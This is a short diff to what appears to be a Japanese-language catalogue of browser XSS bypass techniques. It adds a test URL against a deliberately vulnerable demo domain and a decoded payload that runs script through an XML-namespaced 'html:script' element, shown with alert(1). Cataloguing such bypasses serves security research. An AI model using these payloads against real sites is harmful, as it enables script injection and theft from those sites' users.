@@ -807,6 +807,10 @@ https://vulnerabledoma.in/bypass/text?q=%3C?PXML%3E%3Chtml:script%3Ealert(1)%3C/
 ```html
 <?PXML><html:script>alert(1)</html:script>
 ```
+https://vulnerabledoma.in/bypass/text?q=%3CPXML%3E%3Chtml:script%3Ealert(1)%3C/html:script%3E&xuac=9
+```html
+<PXML><html:script>alert(1)</html:script>
+```
 
 ### リファラの利用
 
